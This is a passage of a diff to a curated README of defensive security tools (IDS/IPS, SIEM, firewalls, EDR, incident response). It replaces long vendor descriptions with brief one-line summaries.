-- 🔥 **[Fortinet FortiGuard IPS](https://www.fortinet.com/)** - Deep packet inspection and virtual patching integrated within the Fortinet Security Fabric, with frequent signature updates from FortiGuard Labs covering newly disclosed CVEs in commercial software, network devices, and web applications. Demonstrates lower false positive rates than anomaly-based competitors and seamless integration with FortiGate firewalls, antivirus, and SIEM. Virtual patching protects vulnerable systems against known exploits before vendor patches are applied.
-- 🛡️ **[Check Point Quantum IPS](https://www.checkpoint.com/)** - Behavioral and signature-based protections integrated into Check Point's Next-Generation Firewall platform, with multi-gigabit throughput and low false positive rates. ThreatCloud intelligence continuously updated from millions of global sensors enables rapid identification of zero-day and emerging threats. Administrators can execute detailed IPS policies controlling packet inspection depth, including bypassing deep inspection for trusted flows to preserve performance.
-- 🕵️ **[Cisco Secure IPS](https://www.cisco.com/)** - Enterprise IPS integrated with Cisco's security portfolio, requiring immediate patching for CVE-2025-20333 (remote code execution) and CVE-2025-20362 (privilege escalation) in Cisco ASA and Firepower devices, which persisted after reboots and upgrades. Organizations using unpatched Firepower devices should treat this as urgent.
-- 🧪 **[IDS-Defender](https://github.com/salhabheba-cyber/IDS-Defender)** - Educational IDS/IPS deployment project using Snort 3 and Suricata on Kali Linux, with practical attack simulation using Hydra (SSH brute force), Nmap (port scan), and SQLmap (SQL injection) to validate detection rules in a controlled lab environment.
-- 📚 **[IDS/IPS Deployment with Snort and Wireshark](https://github.com/eric-lgonz/IDS-IPS-Deployment-and-Traffic-Analysis-with-Snort-and-Wireshark)** - Step-by-step walkthrough for deploying and configuring Snort 3 on Kali Linux, capturing and analyzing network traffic with Wireshark, creating custom detection rules based on known attack patterns, and automating alerts for suspicious behavior.
-- 🔄 **[snort2lua](https://www.kali.org/tools/snort/)** - Conversion utility included with Snort and Suricata that converts Snort 2.x rules and configuration to Snort 3 Lua format, facilitating migration and rule modernization. Used during the Snort-to-Suricata migration process since Suricata supports Snort rule syntax.
+- 🛡️ **[Snort](https://www.snort.org/)** - Open-source IDS/IPS offering signature, protocol, and anomaly-based traffic inspection with Snort 3's modular detection engine.
+- ⚡ **[Suricata](https://suricata.io/)** - High-performance, multithreaded IDS/IPS and network monitoring engine with deep packet inspection, threat detection, and SIEM integration.
+- 🔍 **[Zeek](https://zeek.org/)** - Network security monitoring framework that analyzes traffic, generates detailed logs, and supports threat hunting and forensic investigations.
+- 🏠 **[OSSEC](https://www.ossec.net/)** - Host-based IDS providing log analysis, file integrity monitoring, rootkit detection, and automated threat response.
+- 🏠 **[Samhain](https://launchpad.net/ubuntu/stonking/+source/samhain)** - Multiplatform HIDS for file integrity monitoring, rootkit detection, log analysis, and suspicious process detection.
+- 🧠 **[Splunk](https://www.splunk.com/)** - Security analytics platform for log monitoring, anomaly detection, threat investigation, and automated security workflows.
+- 🎯 **[Palo Alto Networks IPS](https://www.paloaltonetworks.com/)** - Enterprise intrusion prevention system offering signature-based detection, application awareness, and advanced threat protection.
+- 🔥 **[Fortinet FortiGuard IPS](https://www.fortinet.com/)** - IPS solution providing deep packet inspection, vulnerability protection, and regularly updated threat signatures.
+- 🛡️ **[Check Point Quantum IPS](https://www.checkpoint.com/)** - Enterprise IPS combining behavioral analysis, threat intelligence, and signature-based network protection.
+- 🕵️ **[Cisco Secure IPS](https://www.cisco.com/)** - Enterprise intrusion prevention solution integrated with Cisco's network security and threat detection ecosystem.
+- 🧪 **[IDS-Defender](https://github.com/salhabheba-cyber/IDS-Defender)** - Educational IDS/IPS lab using Snort 3 and Suricata to detect simulated attacks such as brute force, port scanning, and SQL injection.
+- 📚 **[IDS/IPS Deployment with Snort and Wireshark](https://github.com/eric-lgonz/IDS-IPS-Deployment-and-Traffic-Analysis-with-Snort-and-Wireshark)** - Practical guide to deploying Snort, analyzing network traffic with Wireshark, and creating custom detection rules.
+- 🔄 **[snort2lua](https://www.kali.org/tools/snort/)** - Snort utility for converting legacy Snort 2.x rules and configurations into Snort 3 Lua format.
 
 ---
 
 
 ## SIEM & Log Analysis
 
-- 🛡️ **[Wazuh](https://wazuh.com/)** - The most complete open-source SIEM available today, shipped as a full platform with an Indexer (OpenSearch-based), Server (collection and analysis engine), Dashboard, and Agent for endpoint telemetry. Provides native security log analysis, vulnerability detection, security configuration assessment, and regulatory compliance reporting without significant third-party integration. Recent releases added unified inventory dashboards for browser extensions, services, users, and groups via the IT Hygiene section, plus a Microsoft Graph API dashboard for monitoring Microsoft 365 activity and audit events, and hot-reload agent configuration without restarting.
-- 📊 **[Graylog](https://graylog.org/)** - Centralizes logs and provides alerting and dashboards through a polished interface. Licensed under the Server Side Public License (SSPL), best described as open-core or source-available. Graylog 7.0 introduced an experimental Model Context Protocol (MCP) endpoint allowing LLM clients to connect directly to a Graylog instance for live queries using natural language prompts. The 7.2 release added the Graylog Agentic Framework with purpose-built agent workflows including an Event Definition Tuning Advisor that reviews noisy detection rules, Detection Chains that correlate individual security events into multi-stage attack campaigns, six built-in watchlists for IP, user, file hash, port, domain, and geolocation values, and a Health Module presenting deployment status in a hierarchical tree.
-- 🏗️ **[Elastic Stack (ELK)](https://www.elastic.co/)** - Infrastructure for log storage, processing, and visualization rather than a complete SIEM. Elastic relicensed Elasticsearch and Kibana back to open source in 2024 under a dual license: AGPL-3.0 or Elastic License 2.0, with the core stack freely available under AGPL. However, SIEM-relevant features including machine learning, alerting, and Elastic Security still require a subscription for production use. The free version lacks a built-in correlation engine (Elastalert partially fills this gap), built-in security rules, and native alerting or reporting, meaning detection rules and correlation logic are yours to create.
-- 🔍 **[OpenSearch](https://opensearch.org/)** - Launched in 2021 as a fork of Elasticsearch and Kibana, led by AWS. Includes OpenSearch (the database) and OpenSearch Dashboards (for visualization and analytics). Provides a fully open-source alternative to the Elastic Stack for log storage and search, though like ELK it is not a complete SIEM out of the box.
-- 🐙 **[Fluentd](https://www.fluentd.org/)** - Log collector and forwarder, not a SIEM. Gathers logs from many sources and routes them to other systems for processing, integrating cleanly with Elasticsearch, OpenSearch, Splunk, and Snowflake. Does not perform threat detection, correlation, or alerting, and has no storage layer. Highly efficient as a log ingestion component but requires pairing with a downstream SIEM for analysis.
-- 🔬 **[Suricata](https://suricata.io/)** - Network IDS/IPS providing deep packet inspection and network monitoring. Integrates with the Elastic Stack for SIEM by utilizing Elasticsearch for storing and querying logs, Filebeat for forwarding data, and Kibana for visualizing network security events. Generates real-time alerts based on detected anomalies or threats that can be forwarded to SIEM platforms for further processing.
-- 🛡️ **[Snort](https://www.snort.org/)** - Widely deployed network intrusion detection system focused on network-based attacks including DDoS, stealth port scans, and OS fingerprinting. Generates alerts for downstream processing and integrates with Elasticsearch, Logstash, and Splunk for correlation. As a standalone tool it lacks log normalization, centralized storage, and response capabilities.
-- 🐍 **[OSSEC](https://www.ossec.net/)** - Open-source host-based intrusion detection system (HIDS) that collects and analyzes log data and offers some SIEM-adjacent capabilities, but lacks the management and analysis components expected of a full SIEM. Has been largely superseded by Wazuh, which is derived from OSSEC and continues active development.
-- 🔎 **[SecurityOnion](https://securityonion.net/)** - Functions as both a SIEM and an intrusion detection system, integrating other open-source tools including Snort, Suricata, and Wazuh to provide comprehensive network and host monitoring and detection. Includes Wireshark for deep traffic analysis and NetworkMiner for packet capture and network investigation.
-- ☁️ **[Google Security Operations (Chronicle SIEM)](https://cloud.google.com/security/products/security-operations)** - Cloud service built on Google's core infrastructure for private retention, analysis, and search of large volumes of security and network telemetry. Normalizes, indexes, correlates, and analyzes data to provide rapid analytics and context for risky activity. In 2026, Google launched a unified rules interface bringing custom and curated rule management into a single workflow, with an advanced rule editor featuring inline error highlights and UDM field definitions on hover, plus a Rules API supporting AIP-160 compliant structured search and batch modifications across multiple rules in a single API request.
-- 🔷 **[Microsoft Sentinel](https://azure.microsoft.com/en-us/products/microsoft-sentinel)** - Cloud-native SIEM with a new Data Lake providing cost-effective long-term storage in an open format, decoupling storage and compute for flexibility. UEBA anomaly detection now supports Check Point, Fortinet, Zscaler, and AWS GuardDuty findings, with ten new rules comparing each user and device against their own history and organization-wide activity to identify anomalous VPN logins, unusual high-risk web category access, security detection streaks on potentially compromised devices, and suspicious administrative changes. Playbook generation using AI is now generally available, creating Python-based automation workflows co-created through a conversational experience with Cline, an AI coding agent. Microsoft Sentinel in the Azure portal will be retired in July 2026, with all customers automatically redirected to the Defender portal.
-- 🔶 **[Exabeam New-Scale Security Operations Platform](https://www.exabeam.com/)** - Cloud-native SIEM with AI-driven analytics and scalable architecture for real-time visibility across environments. New-Scale Analytics builds upon Exabeam Security Analytics with advanced multi-layer risk scoring and business factor adjustments, using machine learning and behavioral analytics to detect sophisticated threats like insider and credential-based attacks. New-Scale Fusion combines SIEM and Analytics with advanced threat detection, integrating UEBA and machine learning to identify risks, automate workflows, and provide actionable insights with seamless third-party integrations.
-- 🔴 **[LogRhythm SIEM](https://logrhythm.com/)** - Platform updates focused on security, performance, and stability. Version 7.23 updated Data-Indexer Java Corretto JRE to 8.0.472, Web-Indexer Java Corretto JDK to 21.0.9, .NET 8 Core to 8.0.22, Grafana to 12.3.0, and Go to 1.24.2 for Case API. CentOS 7 and RHEL 7 have reached end-of-life for Data Indexer support, with customers advised to upgrade to Rocky Linux or RHEL 9. The CrowdStrike Smart Response Plugin issue preventing endpoint connections has been resolved, and the SentinelOne processing policy now correctly parses the response field.
-- ⚡ **[CrowdStrike Falcon Next-Gen SIEM](https://www.crowdstrike.com/)** - Positioned as a Leader in the IDC MarketScape Worldwide SIEM 2026 assessment. Leverages an index-free design powered by the Falcon LogScale engine, enabling lightning-fast searches across expansive retention windows. Native endpoints, identity, and cloud logs are piped directly without re-ingest fees, driving significant reduction in overall TCO. The Agentic SOC announced at Fal.Con 2026 includes coordinated investigations where Charlotte AI sends domain agents to work investigations in parallel, a shared context layer built on Enterprise Graph, certified data pipelines that can cut data storage costs by up to 50 percent, and Charlotte Agentic SOAR with configurable autonomy levels from human-in-the-loop approval to fully autonomous execution.
+- 🛡️ **[Wazuh](https://wazuh.com/)** - Open-source SIEM platform offering log analysis, threat detection, vulnerability monitoring, compliance, and endpoint security.
+- 📊 **[Graylog](https://graylog.org/)** - Centralized log management platform providing log collection, analysis, dashboards, and security alerting.
+- 🏗️ **[Elastic Stack (ELK)](https://www.elastic.co/)** - Log management and analytics stack for collecting, processing, searching, and visualizing security data.
+- 🔍 **[OpenSearch](https://opensearch.org/)** - Open-source search and analytics platform for centralized log storage, monitoring, and visualization.
+- 🐙 **[Fluentd](https://www.fluentd.org/)** - Open-source log collector and forwarder that aggregates logs from multiple sources and routes them to analytics platforms.
+- 🔬 **[Suricata](https://suricata.io/)** - Network IDS/IPS that generates security alerts and integrates with SIEM platforms for network threat monitoring.
+- 🛡️ **[Snort](https://www.snort.org/)** - Network intrusion detection system that identifies suspicious traffic and forwards alerts for security analysis.
+- 🐍 **[OSSEC](https://www.ossec.net/)** - Host-based intrusion detection system offering log analysis, file integrity monitoring, and threat detection.
+- 🔎 **[Security Onion](https://securityonion.net/)** - Security monitoring platform combining SIEM, network intrusion detection, and threat hunting capabilities.
+- ☁️ **[Google Security Operations (Chronicle SIEM)](https://cloud.google.com/security/products/security-operations)** - Cloud-native SIEM for collecting, analyzing, and correlating large volumes of security telemetry.
+- 🔷 **[Microsoft Sentinel](https://azure.microsoft.com/en-us/products/microsoft-sentinel)** - Cloud-native SIEM providing threat detection, security analytics, automation, and incident response.
+- 🔶 **[Exabeam New-Scale Security Operations Platform](https://www.exabeam.com/)** - AI-powered SIEM platform using behavioral analytics and machine learning to detect sophisticated threats.
+- 🔴 **[LogRhythm SIEM](https://logrhythm.com/)** - Enterprise SIEM platform offering centralized log management, threat detection, security analytics, and incident investigation.
+- ⚡ **[CrowdStrike Falcon Next-Gen SIEM](https://www.crowdstrike.com/)** - Next-generation SIEM platform providing real-time security analytics, threat investigation, and AI-powered SOC automation.
 
 ---
 
 
 ## Firewall & Perimeter Security
 
-- 🛡️ **[OPNsense](https://opnsense.org/)** - FreeBSD-based open-source firewall and routing platform that protects every device on the network, offering intrusion detection via Suricata, network-wide DNS filtering, VLAN segmentation for IoT isolation, and traffic reporting. Releases two major versions per year with weekly security updates, WireGuard integration, and API-based automation. The current series (26.1 "Witty Woodpecker") includes Suricata 8 in inline mode and expanded MVC/API firewall rule management.
-- 🔥 **[pfSense](https://www.pfsense.org/)** - The most widely deployed open-source firewall with the largest community and extensive third-party documentation, built on FreeBSD with a browser-based management interface. Available in Community Edition (open source) and pfSense Plus (commercial). Known for extremely stable long-running installations and robust IPsec implementation, though some features are restricted to paid hardware tiers and CE receives security updates with delays compared to OPNsense.
-- 🌐 **[IPFire](https://www.ipfire.org/)** - Hardened Linux firewall with a security-first philosophy, splitting networks into color-coded trust zones (LAN, DMZ, wireless, internet) so untrusted devices are contained by default configuration. Lighter than pfSense and OPNsense, easier to harden, and maintains a strong security patch delivery track record. Core Update 202 (May 2026) moved to OpenVPN 2.7 with Data Channel Offloading for faster VPN speeds and lower CPU usage, while Core Update 200 added IPFire DBL, a built-in domain blocklist.
-- 🧱 **[Fortinet FortiGate](https://www.fortinet.com/)** - Recognized as a Leader in the 2026 Gartner Magic Quadrant for Hybrid Mesh Firewalls for the second consecutive year, ranking highest in Ability to Execute. Built on custom FortiASIC and a single FortiOS operating system spanning physical, virtual, cloud-native, and as-a-service deployments, with innovations in AI-driven operations, post-quantum cryptography (PQC), and multi-cloud orchestration. Offers SASE firewall convergence with cloud-delivered security and on-premises enforcement.
-- 🔵 **[Palo Alto Networks Next-Generation Firewall](https://www.paloaltonetworks.com/)** - Recognized as a Leader in the Gartner Magic Quadrant for Network Firewalls, with PAN-OS software updates enhancing URL filtering, DNS security, IoT security, and threat prevention. The CEO describes SASE customers as "two-and-a-half-times more valuable" than firewall customers, with a unified sales strategy where every core rep sells full network security including zero trust and SASE. Cloud NGFW delivers best-in-class firewalls as a cloud-native service for AWS with pay-as-you-go pricing.
-- 🔷 **[Check Point Quantum](https://www.checkpoint.com/)** - The only vendor listed as a Leader in the Gartner Magic Quadrant for Network Firewalls for the 23rd time, positioned furthest on the Completeness of Vision axis. ThreatCloud provides real-time threat intelligence from hundreds of millions of sensors worldwide, with AI Deep Learning engines stopping 5 times more DNS attacks and 4 times more zero-day phishing vulnerabilities compared to signature-based technologies. Quantum Maestro appliances enable workload movement between data center and cloud.
-- ☁️ **[AWS Network Firewall](https://aws.amazon.com/network-firewall/)** - Managed cloud-native firewall service that provides fine-grained control with a flexible rules engine supporting open-source Suricata rules for intrusion detection and prevention. Centrally managed across all AWS accounts with AWS Firewall Manager, offering managed infrastructure for high availability and simplified log management without the operational overhead of self-managed virtual appliances.
-- 🧪 **[Suricata](https://suricata.io/)** - Multi-threaded intrusion detection and prevention engine with signature-based rules, protocol analysis, and emerging threat detection, integrated directly into OPNsense as its IPS platform. Emphasizes high-speed security and traffic analysis, detecting complex threats like zero-day exploits and evasion techniques.
-- 🛠️ **[Snort](https://www.snort.org/)** - Signature-based intrusion detection and prevention system using predefined rule sets to identify known threats based on patterns and behaviors, focusing on real-time packet inspection to identify and block malicious network traffic.
-- 🔍 **[VyOS](https://vyos.io/)** - Open-source network operating system providing routing alongside firewall features, using a command-line configuration model similar to Juniper or Cisco rather than a web-managed appliance interface. Suited for network engineers who need advanced routing capabilities combined with firewall functionality.
-- 🐧 **[Portmaster](https://safing.io/portmaster/)** - PC-based firewall suite from Safing that hooks into the network stack via a WFP kernel driver on Windows and nfqueue/eBPF on Linux, making every packet visible and stoppable. Provides a live scrolling list of every application's connections and destinations, intercepts stray DNS queries and reroutes them through DoT or DoH resolvers with filter lists to block ads, trackers, and phishing. Core firewall and filtering are free.
-- 🪟 **[Fort Firewall](https://github.com/tnodir/fort)** - Windows-only open-source firewall built on the Windows Filtering Platform, providing app groups, wildcard path matching for folder-level blocking, and rate limiting. Excels at distinguishing individual services sharing svchost.exe, allowing one specific service to be blocked without disrupting the rest — a scenario where Windows Defender's default per-app approach fails.
+- 🛡️ **[OPNsense](https://opnsense.org/)** - Open-source firewall and routing platform offering intrusion prevention, DNS filtering, VLAN segmentation, and VPN support.
+- 🔥 **[pfSense](https://www.pfsense.org/)** - FreeBSD-based firewall providing network protection, traffic management, VPN connectivity, and advanced routing.
+- 🌐 **[IPFire](https://www.ipfire.org/)** - Linux-based firewall featuring network segmentation, intrusion prevention, VPN, and domain filtering.
+- 🧱 **[Fortinet FortiGate](https://www.fortinet.com/)** - Enterprise firewall offering AI-powered threat protection, application control, and network security management.
+- 🔵 **[Palo Alto Networks Next-Generation Firewall](https://www.paloaltonetworks.com/)** - Advanced firewall providing application awareness, zero-day threat prevention, and DNS security.
+- 🔷 **[Check Point Quantum](https://www.checkpoint.com/)** - Enterprise firewall combining real-time threat intelligence, intrusion prevention, and advanced network protection.
+- ☁️ **[AWS Network Firewall](https://aws.amazon.com/network-firewall/)** - Managed cloud firewall providing traffic filtering, intrusion prevention, and centralized AWS network security.
+- 🧪 **[Suricata](https://suricata.io/)** - High-performance IDS/IPS engine offering deep packet inspection, signature-based detection, and network threat monitoring.
+- 🛠️ **[Snort](https://www.snort.org/)** - Open-source network security tool that detects and blocks malicious traffic using signature-based inspection.
+- 🔍 **[VyOS](https://vyos.io/)** - Open-source network operating system combining advanced routing, firewall, and VPN capabilities.
+- 🐧 **[Portmaster](https://safing.io/portmaster/)** - Application-level firewall providing network connection monitoring, DNS filtering, and tracker blocking.
+- 🪟 **[Fort Firewall](https://github.com/tnodir/fort)** - Open-source Windows firewall offering application-based filtering, network access control, and traffic rate limiting.
 
 ---
 
 
 ## Endpoint Security
 
-- 🦅 **[CrowdStrike Falcon](https://www.crowdstrike.com/)** - The market leader in enterprise EDR and the platform that defined much of the modern category. Cloud-native architecture processes all endpoint telemetry in CrowdStrike's cloud, enabling real-time threat intelligence correlation across the entire customer base. The Falcon platform spans NGAV, full EDR, identity protection, threat intelligence, and managed detection and response (MDR) services. Counter Adversary Operations has made major contributions to understanding nation-state threat actors, particularly relevant for organizations facing geopolitical threats. Pricing typically runs US$15-20+ per endpoint per month for full Falcon Enterprise.
-- 🔷 **[Microsoft Defender for Endpoint](https://www.microsoft.com/en-us/security/business/endpoint-security/microsoft-defender-endpoint)** - Matured into a strong enterprise EDR platform, particularly compelling for organizations already using Microsoft 365. Included in Microsoft 365 E5 licensing or available standalone, it provides deep Windows integration that enables detection capabilities other vendors cannot match in pure Windows environments. Integration with Microsoft Sentinel, Entra ID, and Defender for Office 365 creates a coherent XDR architecture for Microsoft-heavy organizations. Many businesses on M365 Business Premium already have Defender for Endpoint included and may not realize it.
-- ⚡ **[SentinelOne Singularity](https://www.sentinelone.com/)** - The primary CrowdStrike competitor with a differentiating capability: autonomous response. Rather than requiring a human analyst to take action after an alert, SentinelOne's AI engine can automatically isolate infected devices, kill malicious processes, and roll back malware-induced changes in real time. The Storyline feature automatically builds a graphical representation of attack chains, linking related events across time to show the complete picture from initial access through to impact. This autonomous mode is particularly valuable for organizations with limited security staff who cannot maintain 24/7 SOC coverage. SentinelOne ranked as an Innovative provider in the ISG Buyers Guide for EDR Platforms 2026.
-- 🛡️ **[Bitdefender GravityZone EDR](https://www.bitdefender.com/)** - Winner of the Cybersecurity Stars Awards 2026 for Best Endpoint Detection and Response Platform. Its primary differentiator is alert quality achieved architecturally: in MITRE ATT&CK Evaluations Round 6, the platform generated just 3 alerts to identify and report an incident compared to an industry median of 209. AV-Comparatives' EDR Detection Validation Test 2026 confirmed this with an 81-to-1 compression ratio, consolidating 245 raw alerts into 3 actionable incidents. Process Protection combines Advanced Threat Control (300+ heuristics and 340 ML features) with kernel-mode Process Introspection that detects process hollowing, code injection, and unauthorized module loading without relying on bypassable user-mode hooks.
-- 🔥 **[FortiEDR](https://www.fortinet.com/)** - Provides real-time, automated endpoint protection with collaborative incident response across workstations, servers, and cloud workloads, including full feature parity for manufacturing and OT systems. Rated Exemplary in the ISG Buyers Guide 2026 , it supports the broadest range of operating systems including legacy Windows XP SP2, Windows Server 2003, and multiple Linux distributions. FortiEDR claims to be the only endpoint solution capable of real-time detection and blocking of advanced threats even on already-compromised endpoints, with kernel-level AI/ML integration on Windows and Linux to block attacks before data loss or ransomware encryption occurs.
-- 🎯 **[LMNTRIX Endpoint Security](https://lmntrix.com/)** - Combines AI-driven prevention, Active EDR visibility, forensic investigation, and rapid containment in a single lightweight agent for Windows, macOS, and Linux. Static AI inspects files before execution while behavioral AI detects fileless attacks, exploits, malicious macros, and scripts. Ransomware activity is blocked before encryption begins. Reports 12x faster investigation and 98% reduction in alert volume through integration with the broader LMNTRIX XDR platform and analyst-led validation.
-- 🏗️ **[Radegast EDR](https://github.com/radegast-edr/radegast-backend)** - Open-source and privacy-respecting EDR platform built with complete end-to-end encryption using age encryption, meaning log data remains private even from the server itself. The built-in SQLite database and self-contained deployment make it easy for smaller teams, home labbers, and families to get started without complex infrastructure. Features device management, configuration packs, encrypted log storage, team collaboration with zero-trust architecture, and agent distribution via the Rustinel eBPF sensor for Linux and Windows.
-- 🦉 **[Owlyshield](https://github.com/HydraDragonAntivirus/Owlyshield)** - Open-source EDR framework written in Rust for Linux and Windows servers, developed by SitinCloud. It analyzes how processes use files to detect intrusions through vulnerability exploitation, with particular focus on Command and Control, exfiltration, and impact tactics. The core concept learns normal behavior of applications and uses novelty detection to identify weak signals of attack. Includes pre-built ransomware protection using XGBoost on Windows, embedded novelty detection with autoencoders on Linux and IoT, and auto-configuration of SELinux to protect exposed applications.
-- 🛡️ **[Sophos Intercept X](https://www.sophos.com/)** - Ranked second overall in the ISG Buyers Guide for EDR Platforms 2026 and rated Exemplary. Market leader in endpoint security with 20.55% market share across 26,132 customers according to 6sense data. The platform combines deep learning neural networks with behavioral analysis, anti-ransomware capabilities, and an integrated XDR platform.
-- 🔵 **[Palo Alto Networks Cortex XDR](https://www.paloaltonetworks.com/)** - Ranked third overall in the ISG Buyers Guide 2026 and rated Exemplary. Built by the firewall vendor with excellent network-endpoint correlation, Cortex XDR unifies endpoint, network, cloud, and identity data into a single detection and response platform. Particularly strong for organizations already using Palo Alto firewalls and requiring tight integration between network and endpoint security controls.
-- 🔶 **[Trend Micro Vision One](https://www.trendmicro.com/)** - Well-established regional vendor with strong APAC support, ranked as an Assurance provider in ISG's 2026 EDR evaluation. The platform includes Email and Collaboration Security, Identity Security, Network Security fed by Deep Discovery Inspector NDR, and Cyber Risk Exposure Management folding vulnerability management, attack-path prediction, and phishing simulation into one place. A Companion AI assistant sits across the console. Some capabilities carry Preview or Coming Soon labels, indicating the platform is mid-roadmap.
-- 🟢 **[Cisco Secure Endpoint](https://www.cisco.com/)** - Rated Innovative in the ISG Buyers Guide 2026, with Cisco achieving highest performance as a Leader in Product Experience. Provides endpoint protection tightly integrated with Cisco's broader security portfolio including SecureX and Umbrella, with strong threat intelligence from Talos.
-- 🔷 **[WithSecure Elements XDR](https://www.withsecure.com/)** - Ranked as a Leader in Customer Experience in the ISG Buyers Guide 2026. Headquartered in Helsinki, Finland, the platform is well-suited for small and midsize organizations, especially those in Europe with data sovereignty requirements. WithSecure announced plans to make its offering available on AWS European Sovereign Cloud in Germany, addressing regulatory and operational sovereignty needs. The 2026 roadmap includes AI-augmented threat investigation, software inventory, patch management, and SaaS application discovery.
-- 🟡 **[Kaspersky Endpoint Security](https://www.kaspersky.com/)** - Rated Innovative in ISG's 2026 EDR evaluation. The platform has extended to space: Kaspersky Endpoint Security for Linux (KESL) Space Edition was developed for hosting provider RUVDS to protect the RUVDSSat1 satellite platform throughout its mission, demonstrating the platform's adaptability to extreme and specialized environments.
-- 🔬 **[Qualys Endpoint Detection and Response](https://www.qualys.com/)** - Rated Innovative in the ISG Buyers Guide 2026 and achieved Leader status in one category. Integrates tightly with Qualys' vulnerability management and compliance platform, making it attractive for organizations already using Qualys for security assessment.
-- 🧪 **[Sentinel Antivirus](https://github.com/mukti-sys/sentinel-antivirus)** - Lightweight open-source antivirus engine for Windows with YARA scanning, PE ML classifier, and kernel minifilter driver. Includes an interactive GUI dashboard, headless CLI scanner, and dynamic sandbox analysis with pure in-memory emulation under 100ms with zero host risk. The hybrid analysis mode runs fast emulation first and falls back to detonation if results are ambiguous. Ships with a 342-test unit suite and standalone binary builds for Windows, Linux, and macOS.
+- 🦅 **[CrowdStrike Falcon](https://www.crowdstrike.com/)** - Cloud-native endpoint security platform offering EDR, antivirus, threat intelligence, and automated threat response.
+- 🔷 **[Microsoft Defender for Endpoint](https://www.microsoft.com/en-us/security/business/endpoint-security/microsoft-defender-endpoint)** - Enterprise endpoint protection providing threat detection, vulnerability management, and integration with Microsoft security services.
+- ⚡ **[SentinelOne Singularity](https://www.sentinelone.com/)** - AI-powered EDR platform offering autonomous threat detection, malware removal, device isolation, and attack rollback.
+- 🛡️ **[Bitdefender GravityZone EDR](https://www.bitdefender.com/)** - Endpoint detection and response solution providing behavioral analysis, ransomware protection, and advanced threat detection.
+- 🔥 **[FortiEDR](https://www.fortinet.com/)** - Automated endpoint protection with real-time threat detection, ransomware prevention, and incident response.
+- 🎯 **[LMNTRIX Endpoint Security](https://lmntrix.com/)** - AI-driven endpoint security platform combining threat prevention, behavioral detection, forensic investigation, and rapid containment.
+- 🏗️ **[Radegast EDR](https://github.com/radegast-edr/radegast-backend)** - Open-source EDR platform featuring encrypted log storage, device management, and endpoint monitoring.
+- 🦉 **[Owlyshield](https://github.com/HydraDragonAntivirus/Owlyshield)** - Open-source Rust-based EDR framework detecting suspicious process behavior, ransomware, and data exfiltration.
+- 🛡️ **[Sophos Intercept X](https://www.sophos.com/)** - Endpoint protection platform combining deep learning, behavioral analysis, ransomware defense, and XDR capabilities.
+- 🔵 **[Palo Alto Networks Cortex XDR](https://www.paloaltonetworks.com/)** - Extended detection and response platform correlating endpoint, network, cloud, and identity threats.
+- 🔶 **[Trend Micro Vision One](https://www.trendmicro.com/)** - Enterprise security platform combining endpoint protection, XDR, identity security, and threat intelligence.
+- 🟢 **[Cisco Secure Endpoint](https://www.cisco.com/)** - Endpoint protection solution offering malware detection, threat intelligence, and integration with Cisco security products.
+- 🔷 **[WithSecure Elements XDR](https://www.withsecure.com/)** - Cloud-based security platform providing endpoint protection, threat detection, investigation, and response.
+- 🟡 **[Kaspersky Endpoint Security](https://www.kaspersky.com/)** - Endpoint protection solution offering malware detection, exploit prevention, and centralized security management.
+- 🔬 **[Qualys Endpoint Detection and Response](https://www.qualys.com/)** - Endpoint security solution integrating threat detection with vulnerability management and compliance monitoring.
+- 🧪 **[Sentinel Antivirus](https://github.com/mukti-sys/sentinel-antivirus)** - Open-source Windows antivirus featuring YARA scanning, machine learning detection, and sandbox analysis.
 
 ---
 
 
 ## Incident Response
 
-- 🦖 **[Velociraptor](https://github.com/Velocidex/velociraptor)** - Enterprise-scale incident response and hunting platform with 3,000+ GitHub stars, deploying agents across endpoints to execute VQL (Velociraptor Query Language) queries remotely and collect forensic artifacts at scale. Key capabilities include remote artifact collection without physical endpoint access, simultaneous querying across 10,000+ endpoints, continuous monitoring with automated alerting on suspicious artifacts, and built-in timeline analysis. Version 0.7.0 rewrote the client index for sub-second searches across 100k+ clients, added a paged collections view for heavily-collected endpoints, introduced the ntfs_vss accessor for automatic Volume Shadow Copy analysis with deduplication, and incorporated the SQLiteHunter artifact as a one-stop shop for browser and OS SQLite analysis. Version 0.7.1 added native Sigma rule support directly on endpoints without forwarding events to a central SIEM, plus an SSH/SCP accessor for investigating devices where agents cannot be installed.
-- 🔬 **[Volatility 3](https://github.com/volatilityfoundation/volatility3)** - The reference framework for memory forensics with 2,500+ GitHub stars, rewritten in Python 3 with a modular plugin architecture supporting Windows XP through 11, Server equivalents, and Linux 2.6.18 through latest kernels. Essential plugins include `windows.pslist` and `windows.psscan` for listing visible and hidden processes, `windows.malfind` for detecting in-memory code injection, `windows.netscan` for active network connections, `windows.handles` for open handles per process, and `windows.cmdline` for process command lines. The official parity release in May 2025 achieved full replacement capability for Volatility 2 in modern investigations, with generic output formats including aligned tables, CSV, JSON, and JSONL, consistent data extraction configuration across all plugins via `--dump` and `-o` options, and column-specific filtering for precise output.
-- 🧰 **[KAPE (Kroll Artifact Parser and Extractor)](https://www.kroll.com/kape)** - Windows-native triage tool for rapidly collecting forensic artifacts including registry hives, $MFT, event logs, prefetch, browser databases, and LNK files without triggering anti-tamper protections. Uses a two-phase architecture: Targets (.tkape files) define what to collect via raw NTFS file system access, while Modules (.mkape files) wrap external binaries like Eric Zimmerman's PECmd, MFTECmd, and RECmd to emit normalized CSV/JSON output. The `!EZParser` compound module runs the full EZ Tools suite against a collection. Supports Volume Shadow Copies via `--vss` for historical artifact recovery, VHDX/ZIP packaging with hashing for chain of custody, and batch-mode deployment across fleets via PSExec, EDR live response, or SOAR. Free with registration required.
-- 💾 **[AVML (Acquire Volatile Memory for Linux)](https://github.com/microsoft/avml)** - Microsoft's static binary for acquiring memory on Linux systems during incident response, designed for environments where software installation is not possible. Generates dumps compatible with Volatility and LiME, with 700+ GitHub stars and active maintenance. Portable with no dependencies, making it ideal for IR where you need memory capture without touching the endpoint's package management or introducing persistent changes.
-- 🐧 **[LiME (Linux Memory Extractor)](https://github.com/504ensicsLabs/LiME)** - Linux kernel module for acquiring memory dumps, older than AVML but supporting additional formats and more kernel versions. With 1,700+ GitHub stars, it remains a standard tool for Linux memory acquisition in incident response engagements where kernel module loading is permitted.
-- 🔍 **[GRR Rapid Response](https://github.com/google/grr)** - Google's open-source incident response framework focused on remote live forensics, with a Python agent installed on target systems and server infrastructure managing client communication. Version 4.0.0 (December 2025) added capabilities for searching files by path, regex, and content matching; listing directories or full disk timelines; collecting files and OS primitives like devices and alternate data streams; enumerating processes and open network connections; and scanning process memory with YARA rules. Supports scheduled Hunts across fleets, with offline endpoints picking up hunts when reconnecting, and multi-party authorization for team-based investigations.
